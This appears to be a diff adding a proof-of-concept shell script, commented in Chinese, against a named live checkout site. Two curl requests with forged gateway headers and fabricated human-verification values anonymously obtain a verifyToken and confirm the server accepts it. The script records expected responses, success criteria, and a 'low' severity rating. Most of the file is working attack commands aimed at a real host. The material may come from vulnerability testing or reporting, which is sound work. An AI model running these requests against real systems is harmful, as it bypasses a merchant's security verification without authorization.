@@ -1,0 +1,45 @@
+# ===== 前置 =====
+# 目标：XYAdmin/RuoYi 风格收银台（Vue/Vite SPA + /prod-api，wpcc/Xcdn 前置）
+# 零账号 / 零 Cookie / 零 Authorization —— 这是漏洞本体
+# 必须有 3 个伪头（wpcc/Xcdn 前置契约），缺任一 → 「非法请求」
+#   Visitorid: <32 位字母数字，与 body.k 保持一致>
+#   Timestamp: <当前 epoch 毫秒>
+#   Scheme:    https:
+# 本机有系统代理时务必 --noproxy '*'
+
+HOST='https://xcy.jnrc8.com'
+VID='<32位随机字母数字>'          # 例：a1b2c3d4e5f6g7h8i9j0k1l2m3n4o5p6
+TS=$(date +%s%3N)
+
+# ---- 步骤 1：匿名换取 verifyToken（伪造 mm/cc/ttc 即可）----
+curl -sk --noproxy '*' -X POST "$HOST/prod-api/human/verify" \
+  -H "Visitorid: $VID" \
+  -H "Timestamp: $TS" \
+  -H "Scheme: https:" \
+  -H 'Content-Type: application/json' \
+  -d "{\"k\":\"$VID\",\"t\":$TS,\"mm\":15,\"cc\":3,\"ttc\":2600}"
+
+# 期望（实测回显）：
+# HTTP 200
+# {"code":200,"msg":"操作成功","data":{"success":true,"message":"验证成功",
+#   "verifyToken":"<32位新token>","expiresAt":1795032525886,"duration":1}}
+
+# ---- 步骤 2：服务端自证该校验认可该 token ----
+# 把步骤 1 拿到的 verifyToken 代入
+curl -sk --noproxy '*' -X POST "$HOST/prod-api/human/verify/token" \
+  -H 'Content-Type: application/json' \
+  -d '{"token":"<步骤1的verifyToken>"}'
+
+# 期望：
+# HTTP 200 {"code":200,"msg":"操作成功","data":{"value":true},"duration":1}
+
+# ===== 判据 =====
+# 命中：success:true + 每次调用 verifyToken 都不同（每次新签发，非缓存）
+#       + verify/token 回 data.value=true（服务端认可，不是前端摆设）
+# 加强结论（若成立则危害上调）：错误/空 k、缺失 mm/cc/ttc 仍 success
+#       ⇒ 连参数校验也没有
+# 危害边界（实测）：该 token 并不能让 /dspay/orderNo/<单号> 等订单详情放行，
+#       故当前只算绕过支付页「安全验证」流程，评级 low
+
+# ===== 前端契约来源 =====
+# gw_HumanVerify.*.js：POST /human/verify {k,t,mm,cc,ttc}；POST /human/verify/token {token}
